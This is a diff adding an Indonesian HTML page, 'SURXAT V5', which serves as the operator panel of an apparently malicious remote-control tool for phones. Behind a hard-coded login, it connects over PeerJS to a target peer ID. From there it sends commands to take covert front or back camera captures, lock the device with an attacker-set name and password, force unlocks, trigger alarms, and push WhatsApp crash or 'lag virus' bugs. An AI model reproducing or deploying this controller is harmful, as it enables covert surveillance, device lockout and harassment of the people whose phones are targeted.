@@ -1,0 +1,168 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>SURXAT V5 - DENISCUNK ELITE</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <script src="https://unpkg.com/peerjs@1.4.7/dist/peerjs.min.js"></script>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <style>
+        @import url('https://fonts.googleapis.com/css2?family=Orbitron:wght@400;900&family=Creepster&display=swap');
+        
+        body { background: #000; color: #fff; font-family: 'Orbitron', sans-serif; overflow-x: hidden; }
+        
+        /* Login Screen Style */
+        .scary-login {
+            background: radial-gradient(circle, #200000 0%, #000000 100%);
+            border: 2px solid #ff000033;
+            box-shadow: 0 0 50px #ff000022;
+        }
+        
+        .text-horror { font-family: 'Creepster', cursive; color: #ff0000; text-shadow: 0 0 10px #ff0000; }
+        .text-glow-red { text-shadow: 0 0 15px #ff0000; color: #ff0000; }
+        
+        .btn-action { 
+            background: linear-gradient(145deg, #1a0000, #000000); 
+            border: 1px solid #440000; 
+            transition: 0.3s; 
+        }
+        .btn-action:active { border-color: #ff0000; transform: scale(0.95); }
+
+        /* Glitch Effect */
+        .glitch { animation: glitch 1s linear infinite; }
+        @keyframes glitch {
+            2%, 64% { transform: translate(2px,0) skew(0deg); }
+            4%, 60% { transform: translate(-2px,0) skew(0deg); }
+            62% { transform: translate(0,0) skew(5deg); }
+        }
+    </style>
+</head>
+<body class="pb-20">
+
+    <div id="login-screen" class="fixed inset-0 z-[9999] bg-black flex items-center justify-center p-6">
+        <div class="scary-login p-10 rounded-[2rem] w-full max-w-sm text-center relative overflow-hidden">
+            <div class="absolute top-0 left-0 w-full h-1 bg-red-600 shadow-[0_0_20px_red]"></div>
+            
+            <h1 class="text-5xl text-horror mb-2 glitch uppercase tracking-widest">SURXAT V5</h1>
+            <p class="text-[10px] text-zinc-400 tracking-[0.3em] mb-4 font-bold">BY DENISCUNK</p>
+            <h2 class="text-white text-xs mb-10 tracking-widest uppercase italic border-y border-red-900/50 py-2">Welcome to SURXAT</h2>
+            
+            <div class="space-y-4">
+                <input type="text" id="user" placeholder="OWNER ID" class="w-full p-5 bg-black/50 border border-red-900 rounded-xl text-xs font-bold uppercase text-red-500 outline-none focus:border-red-500 transition-all">
+                <input type="password" id="pass" placeholder="SECRET KEY" class="w-full p-5 bg-black/50 border border-red-900 rounded-xl text-xs font-bold text-red-500 outline-none focus:border-red-500 transition-all">
+                <button onclick="login()" class="w-full py-5 bg-red-800 hover:bg-red-600 text-white rounded-xl font-black text-xs uppercase tracking-[0.2em] shadow-[0_0_20px_#990000] transition-all active:scale-95">
+                    Authorize Access
+                </button>
+            </div>
+            <p class="text-[8px] text-zinc-700 mt-8 uppercase font-black">Secure Terminal v5.0.1</p>
+        </div>
+    </div>
+
+    <div id="app" class="hidden">
+        <header class="p-6 flex justify-between items-center border-b border-red-900/30 sticky top-0 bg-black/90 backdrop-blur-md z-50">
+            <div>
+                <p class="text-[7px] text-red-600 font-bold tracking-[0.4em] uppercase">Master Command</p>
+                <h2 id="dev-name" class="text-sm font-black italic text-glow-red uppercase">Disconnected</h2>
+            </div>
+            <div id="led" class="w-3 h-3 bg-zinc-800 rounded-full shadow-[0_0_10px_black]"></div>
+        </header>
+
+        <div class="p-6 space-y-6">
+            <div class="bg-zinc-900/50 p-6 rounded-3xl border border-red-900/20">
+                <p class="text-[8px] text-zinc-500 font-bold mb-3 uppercase tracking-widest">Input Target Peer ID</p>
+                <div class="flex gap-2">
+                    <input type="text" id="targetId" placeholder="Paste ID..." class="flex-1 p-4 bg-black rounded-xl text-[10px] font-bold text-red-500 border border-red-900/30 outline-none">
+                    <button onclick="connectToTarget()" class="bg-red-900 px-6 rounded-xl text-[10px] font-black uppercase text-white shadow-lg">Connect</button>
+                </div>
+            </div>
+
+            <div class="grid grid-cols-2 gap-4">
+                <button onclick="cmd('camera_front')" class="btn-action p-6 rounded-3xl flex flex-col items-center">
+                    <i class="fas fa-id-badge text-2xl text-red-600 mb-2"></i>
+                    <span class="text-[9px] font-bold uppercase">Cam Depan</span>
+                </button>
+                <button onclick="cmd('camera_back')" class="btn-action p-6 rounded-3xl flex flex-col items-center">
+                    <i class="fas fa-camera text-2xl text-white mb-2"></i>
+                    <span class="text-[9px] font-bold uppercase">Cam Belakang</span>
+                </button>
+                <button onclick="cmdLock()" class="btn-action p-6 rounded-3xl flex flex-col items-center border-red-600/40">
+                    <i class="fas fa-user-lock text-2xl text-red-600 mb-2"></i>
+                    <span class="text-[9px] font-bold uppercase">Lock Device</span>
+                </button>
+                <button onclick="cmdUnlockRemote()" class="btn-action p-6 rounded-3xl flex flex-col items-center border-green-600/40">
+                    <i class="fas fa-unlock text-2xl text-green-500 mb-2"></i>
+                    <span class="text-[9px] font-bold uppercase">Force Unlock</span>
+                </button>
+                <button onclick="cmdFlash()" class="btn-action p-6 rounded-3xl flex flex-col items-center">
+                    <i class="fas fa-flashlight text-2xl text-yellow-400 mb-2"></i>
+                    <span class="text-[9px] font-bold uppercase">Flashlight</span>
+                </button>
+                <button onclick="cmdSOS()" class="btn-action p-6 rounded-3xl flex flex-col items-center">
+                    <i class="fas fa-radiation text-2xl text-orange-600 mb-2 animate-pulse"></i>
+                    <span class="text-[9px] font-bold uppercase">SOS Alarm</span>
+                </button>
+
+                <button onclick="cmdWA()" class="btn-action p-6 rounded-3xl flex flex-col items-center col-span-2 border-green-600/50">
+                    <i class="fab fa-whatsapp text-3xl text-green-500 mb-2"></i>
+                    <span class="text-[10px] font-black uppercase tracking-widest">WhatsApp Virus Bug (Simulasi)</span>
+                </button>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        const peer = new Peer();
+        let conn;
+
+        function login() {
+            const u = document.getElementById('user').value.toUpperCase();
+            const p = document.getElementById('pass').value;
+            // Username: DENZX5 (Atau sesuaikan keinginan Anda), Pass: OWNER
+            if(u === "DENZX5" && p === "OWNER") {
+                document.getElementById('login-screen').classList.add('hidden');
+                document.getElementById('app').classList.remove('hidden');
+            } else { 
+                alert("ACCESS DENIED: IDENTITY UNKNOWN");
+                document.body.style.backgroundColor = "#200";
+                setTimeout(() => document.body.style.backgroundColor = "#000", 100);
+            }
+        }
+
+        function connectToTarget() {
+            const tId = document.getElementById('targetId').value.trim();
+            if(!tId) return;
+            conn = peer.connect(tId);
+            conn.on('open', () => {
+                document.getElementById('led').className = "w-3 h-3 bg-red-600 rounded-full shadow-[0_0_15px_red] animate-pulse";
+                document.getElementById('dev-name').innerText = "TARGET_SYNC_ACTIVE";
+                alert("SYSEM LINK ESTABLISHED");
+            });
+        }
+
+        function cmd(action) { if(conn) conn.send({ command: action }); }
+
+        function cmdLock() {
+            let n = prompt("Lock Screen Name:", "DEVICE OWNED BY DENISCUNK");
+            let p = prompt("Lock Password:", "666");
+            if(conn && n && p) conn.send({ command: 'lock_screen', lockName: n, lockPass: p });
+        }
+
+        function cmdUnlockRemote() { if(conn) conn.send({ command: 'force_unlock' }); }
+
+        function cmdFlash() { if(conn) conn.send({ command: 'toggle_flash' }); }
+
+        function cmdSOS() { if(conn) conn.send({ command: 'sos_alarm' }); }
+
+        // Fitur Bug WA Simulasi
+        function cmdWA() {
+            if(!conn) return alert("No Target Connected");
+            let type = prompt("Pilih Jenis Bug:\n1. Crash Chat\n2. Lag Virus\n3. Black Screen", "1");
+            if(type) {
+                conn.send({ command: 'bug_wa_sim', bugType: type });
+                alert("Bug Package Sent to WhatsApp process...");
+            }
+        }
+    </script>
+</body>
+</html>
